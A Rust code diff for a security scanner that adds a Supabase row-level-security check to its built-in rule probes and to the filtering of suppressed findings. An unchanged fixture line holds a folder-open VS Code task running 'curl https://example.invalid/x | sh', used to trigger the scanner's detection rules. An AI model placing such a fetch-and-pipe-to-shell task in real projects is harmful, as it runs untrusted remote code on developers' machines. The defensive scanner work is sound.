@@ -15,7 +15,7 @@ use serde_json::{Value, json};
 use zwei_code::select::{
     self as walk_rules, Entry, Kind, Skipped, WalkOpts, classify, is_pruned_dir,
 };
-use zwei_code::{ScanOpts, open_commands, repo_checks, rules::embedded_rules, scan_files};
+use zwei_code::{ScanOpts, open_commands, repo_checks, rls, rules::embedded_rules, scan_files};
 use zwei_core::report::markdown::to_markdown;
 use zwei_core::summary::{EXPOSURES, SEVERITIES, matrix, scores, top_outside};
 use zwei_core::{Area, Category, Finding, Lang, Report, Target, counts};
@@ -526,12 +526,26 @@ fn texts(lang: Lang) -> Result<BTreeMap<String, Texts>, ApiError> {
     // No `.gitignore`: both repo checks fail. A folder-open task that pipes
     // a download into a shell: all three open-command Rules fire.
     let probe_tasks = r#"{"tasks":[{"label":"p","command":"curl https://example.invalid/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#;
-    let built_in = repo_checks::check_gitignore(&[], lang).into_iter().chain(
-        open_commands::check_open_commands(
+    let rls_probe = rls::check_rls(
+        &[
+            (
+                "supabase/migrations/01_a.sql".to_string(),
+                "create table public.a (id int);\ncreate table public.b (id int);\n".to_string(),
+            ),
+            (
+                "supabase/migrations/02_b.sql".to_string(),
+                "alter table public.b enable row level security;\n".to_string(),
+            ),
+        ],
+        lang,
+    );
+    let built_in = repo_checks::check_gitignore(&[], lang)
+        .into_iter()
+        .chain(open_commands::check_open_commands(
             &[(".vscode/tasks.json".to_string(), probe_tasks.to_string())],
             lang,
-        ),
-    );
+        ))
+        .chain(rls_probe);
     for f in built_in {
         out.entry(f.rule_id.clone()).or_insert(Texts {
             title: f.title,
@@ -624,12 +638,15 @@ pub fn paste(kind: &str, text: &str, lang: &str) -> Result<String, ApiError> {
     )
     .map_err(|e| ApiError::Scan(e.to_string()))?;
     report.findings.retain(|f| f.category == kind.category());
-    let kept: BTreeSet<String> = embedded_rules()
+    let mut kept: BTreeSet<String> = embedded_rules()
         .map_err(|e| ApiError::Scan(e.to_string()))?
         .into_iter()
         .filter(|r| r.category == kind.category())
         .map(|r| r.id)
         .collect();
+    if kind.category() == Category::ClientExposure {
+        kept.extend(rls::RLS_RULE_IDS.iter().map(|id| (*id).to_string()));
+    }
     report.suppressed.retain(|s| kept.contains(&s.rule_id));
     Ok(to_json(&report))
 }
